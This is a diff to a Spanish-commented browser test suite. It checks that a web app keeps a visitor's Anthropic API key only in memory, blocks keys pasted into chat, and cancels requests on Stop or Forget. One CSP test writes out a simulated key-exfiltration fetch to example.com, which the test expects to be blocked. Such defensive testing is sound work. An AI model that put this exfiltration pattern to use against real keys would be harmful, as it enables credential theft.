@@ -48,6 +48,12 @@ const nextAnthropicResponse = () => scriptedResponses.shift() ?? fakeTextRespons
 /** Peticiones que hizo la página (todas, con sus headers) y las que llegaron a api.anthropic.com. */
 const pageRequests: { url: string; headers: Record<string, string>; postData?: string }[] = [];
 const anthropicRequests: { url: string; method: string; headers: Record<string, string> }[] = [];
+/** Peticiones a api.anthropic.com que el navegador canceló (Detener, u Olvidar la key a mitad de un mensaje). */
+const cancelledAnthropicRequests: string[] = [];
+const requestUrls = new Map<string, string>();
+/** Si es true, el siguiente POST a la API queda sin responder (para probar la cancelación). */
+let holdNextAnthropicResponse = false;
+let heldAnthropicRequests = 0;
 
 // ---------- cliente CDP mínimo ----------
 
@@ -130,6 +136,11 @@ before(async () => {
     if (data.method === 'Network.requestWillBeSent') {
       const { url, headers, postData } = data.params.request;
       pageRequests.push({ url, headers, postData });
+      requestUrls.set(data.params.requestId, url);
+    }
+    if (data.method === 'Network.loadingFailed' && data.params.canceled) {
+      const url = requestUrls.get(data.params.requestId) ?? '';
+      if (url.startsWith(ANTHROPIC_ORIGIN)) cancelledAnthropicRequests.push(url);
     }
     if (data.method === 'Fetch.requestPaused') void answerAnthropic(data.params);
   });
@@ -157,6 +168,11 @@ after(async () => {
 async function answerAnthropic(params: { requestId: string; request: { url: string; method: string; headers: Record<string, string> } }) {
   const { requestId, request } = params;
   anthropicRequests.push({ url: request.url, method: request.method, headers: request.headers });
+  if (request.method === 'POST' && holdNextAnthropicResponse) {
+    holdNextAnthropicResponse = false;
+    heldAnthropicRequests++;
+    return; // sin respuesta: la petición queda en vuelo hasta que la página la cancele
+  }
   const body = request.method === 'OPTIONS' ? '' : JSON.stringify(nextAnthropicResponse());
   await send('Fetch.fulfillRequest', {
     requestId,
@@ -296,7 +312,7 @@ test('sin key, la grabación de C2 se reproduce paso a paso: avanza, retrocede, 
   assert.equal(anthropicRequests.length, requestsBefore, 'la grabación no llamó a api.anthropic.com');
 });
 
-test('sin key, la pestaña de la key pide la del visitante; al ponerla queda solo en sessionStorage', { skip }, async () => {
+test('sin key, la pestaña de la key pide la del visitante; al ponerla queda solo en memoria: ni en el almacenamiento ni en el DOM', { skip }, async () => {
   await evaluate(`document.querySelector('#key-status-button').click()`);
   const before = await evaluate<Record<string, unknown>>(`({
     drawerOpen: document.querySelector('#drawer').open,
@@ -329,14 +345,22 @@ test('sin key, la pestaña de la key pide la del visitante; al ponerla queda sol
   })()`);
   await waitFor(`document.querySelector('#active-key-status').textContent.includes('Key activa')`, 'la key activa');
   const stored = await evaluate<Record<string, unknown>>(`({
-    session: sessionStorage.getItem('ta.anthropic_api_key'),
+    session: JSON.stringify(sessionStorage),
     local: JSON.stringify(localStorage),
+    cookies: document.cookie,
+    input: document.querySelector('#api-key-input').value,
+    keyInDom: document.documentElement.outerHTML.includes('${VISITOR_API_KEY}'),
+    status: document.querySelector('#active-key-status').textContent,
     chips: document.querySelector('#config-chips').textContent,
     chip: document.querySelector('#key-status-button').dataset.state,
     errorHidden: document.querySelector('#key-error').hidden,
   })`);
-  assert.equal(stored.session, VISITOR_API_KEY);
+  assert.ok(!String(stored.session).includes('sk-ant-'), 'no va a sessionStorage: no queda en disco ni vuelve al restaurar la pestaña');
   assert.ok(!String(stored.local).includes('sk-ant-'), 'nunca va a localStorage');
+  assert.equal(stored.cookies, '');
+  assert.equal(stored.input, '', 'el campo se vacía al aceptar la key');
+  assert.equal(stored.keyInDom, false, 'la key completa no queda escrita en ninguna parte de la página');
+  assert.match(String(stored.status), new RegExp(`sk-ant-…${VISITOR_API_KEY.slice(-4)}$`), 'solo se muestran los últimos 4 caracteres');
   assert.match(String(stored.chips), /api\.anthropic\.com/);
   assert.equal(stored.chip, 'active');
   assert.equal(stored.errorHidden, true);
@@ -448,6 +472,84 @@ test('paso a paso en vivo: el agente no vuelve a llamar a Claude hasta que la pe
   await evaluate(`document.querySelector('#step-mode-toggle').click()`);
 });
 
+// ---------- Protecciones de la key durante la conversación ----------
+
+const postCount = () => anthropicRequests.filter((request) => request.method === 'POST').length;
+const chatText = () => evaluate<string>(`document.querySelector('#messages').textContent`);
+const historyLength = () =>
+  evaluate<number>(`(async () => {
+    const [{ engine }, { appState }] = await Promise.all([import('/js/agent.js'), import('/js/state.js')]);
+    return engine.getHistory(appState.session.session_id).length;
+  })()`);
+const typeAndSend = (text: string) =>
+  evaluate(`(() => {
+    document.querySelector('#message-input').value = ${JSON.stringify(text)};
+    document.querySelector('#send-button').click();
+  })()`);
+/** Espera (del lado de Node) a que una condición se cumpla. */
+async function waitUntil(condition: () => boolean, description: string, timeoutMs = 15_000) {
+  const deadline = Date.now() + timeoutMs;
+  while (Date.now() < deadline) {
+    if (condition()) return;
+    await sleep(25);
+  }
+  assert.fail(`Tiempo agotado esperando: ${description}`);
+}
+
+test('una API key pegada por error en el chat no se envía ni se dibuja', { skip }, async () => {
+  const postsBefore = postCount();
+  const historyBefore = await historyLength();
+  await typeAndSend('mi key es sk-ant-api03-pegadaPorError_1234567890, ¿me ayudas?');
+  await waitFor(`document.querySelector('#messages').textContent.includes('parece contener una API key')`, 'el aviso');
+  assert.ok(!(await chatText()).includes('pegadaPorError'), 'la key no llega a verse en el chat');
+  assert.equal(await evaluate(`document.querySelector('#message-input').value`), '', 'ni queda en el campo');
+  assert.equal(postCount(), postsBefore, 'no se llamó a la API');
+  assert.equal(await historyLength(), historyBefore);
+  assert.equal(await evaluate(`document.querySelector('#send-button').hidden`), false);
+});
+
+test('Detener corta la llamada a Claude en vuelo y deshace el mensaje', { skip }, async () => {
+  const historyBefore = await historyLength();
+  const cancelledBefore = cancelledAnthropicRequests.length;
+  const heldBefore = heldAnthropicRequests;
+  holdNextAnthropicResponse = true;
+  await typeAndSend('¿sigues ahí?');
+  await waitUntil(() => heldAnthropicRequests === heldBefore + 1, 'la petición en vuelo');
+  assert.deepEqual(await evaluate(`[document.querySelector('#send-button').hidden, document.querySelector('#stop-button').hidden]`), [true, false]);
+
+  await evaluate(`document.querySelector('#stop-button').click()`);
+  await waitFor(`document.querySelector('#messages').textContent.includes('Turno cancelado')`, 'el aviso de cancelación');
+  await waitUntil(() => cancelledAnthropicRequests.length === cancelledBefore + 1, 'la petición cancelada en la red');
+  assert.deepEqual(await evaluate(`[document.querySelector('#send-button').hidden, document.querySelector('#stop-button').hidden]`), [false, true]);
+  assert.equal(await historyLength(), historyBefore, 'el turno cancelado no queda en el historial');
+});
+
+test('Olvidar la key a mitad de un mensaje corta la llamada y la key deja de estar', { skip }, async () => {
+  const cancelledBefore = cancelledAnthropicRequests.length;
+  const heldBefore = heldAnthropicRequests;
+  holdNextAnthropicResponse = true;
+  await typeAndSend('otra pregunta');
+  await waitUntil(() => heldAnthropicRequests === heldBefore + 1, 'la petición en vuelo');
+
+  await evaluate(`(() => {
+    document.querySelector('#key-status-button').click();
+    document.querySelector('#forget-key-button').click();
+  })()`);
+  await waitUntil(() => cancelledAnthropicRequests.length === cancelledBefore + 1, 'la petición cancelada en la red');
+  await waitFor(`document.querySelector('#key-status-button').dataset.state === 'missing'`, 'el chip sin key');
+  await waitFor(`document.querySelector('#stop-button').hidden`, 'el fin del turno');
+  assert.match(await evaluate<string>(`document.querySelector('#active-key-status').textContent`), /Sin key/);
+  await evaluate(`document.querySelector('#drawer-close-button').click()`);
+
+  // Sin key, un mensaje nuevo no sale del navegador.
+  const postsBefore = postCount();
+  await typeAndSend('¿hola?');
+  await waitFor(`document.querySelector('#drawer').open`, 'el panel de la key abierto');
+  await sleep(100);
+  assert.equal(postCount(), postsBefore);
+  await evaluate(`document.querySelector('#drawer-close-button').click()`);
+});
+
 test('la página no registró errores en la consola (incluida la CSP)', { skip }, () => {
   assert.deepEqual(browserErrors, []);
 });
@@ -456,11 +558,34 @@ test('la CSP bloquea mandar datos a cualquier otro sitio', { skip }, async () =>
   const result = await evaluate<{ fetch: string; violation: string | null }>(`(async () => {
     let violation = null;
     document.addEventListener('securitypolicyviolation', (event) => (violation = event.violatedDirective + ' ' + event.blockedURI), { once: true });
-    const outcome = await fetch('https://example.com/robar?key=' + sessionStorage.getItem('ta.anthropic_api_key'))
+    const outcome = await fetch('https://example.com/robar?key=valor-canario')
       .then(() => 'enviado', () => 'bloqueado');
     await new Promise((resolve) => setTimeout(resolve, 50));
     return { fetch: outcome, violation };
   })()`);
   assert.equal(result.fetch, 'bloqueado');
   assert.match(String(result.violation), /^connect-src https:\/\/example\.com/);
+});
+
+test('al recargar la página la key no vuelve: hay que ponerla de nuevo', { skip }, async () => {
+  await evaluate(`(() => {
+    document.querySelector('#key-status-button').click();
+    const input = document.querySelector('#api-key-input');
+    input.value = '${VISITOR_API_KEY}';
+    input.dispatchEvent(new Event('input'));
+    if (!document.querySelector('#key-risks-checkbox').checked) document.querySelector('#key-risks-checkbox').click();
+    document.querySelector('#use-key-button').click();
+  })()`);
+  await waitFor(`document.querySelector('#key-status-button').dataset.state === 'active'`, 'la key activa');
+
+  await send('Page.reload');
+  await waitFor(`document.readyState === 'complete' && document.querySelector('#config-chips')?.textContent.includes('modelo')`, 'la página recargada');
+  const after = await evaluate<Record<string, unknown>>(`({
+    chip: document.querySelector('#key-status-button').dataset.state,
+    storage: JSON.stringify(sessionStorage) + JSON.stringify(localStorage),
+    keyInDom: document.documentElement.outerHTML.includes('${VISITOR_API_KEY}'),
+  })`);
+  assert.equal(after.chip, 'missing');
+  assert.ok(!String(after.storage).includes('sk-ant-'));
+  assert.equal(after.keyInDom, false);
 });
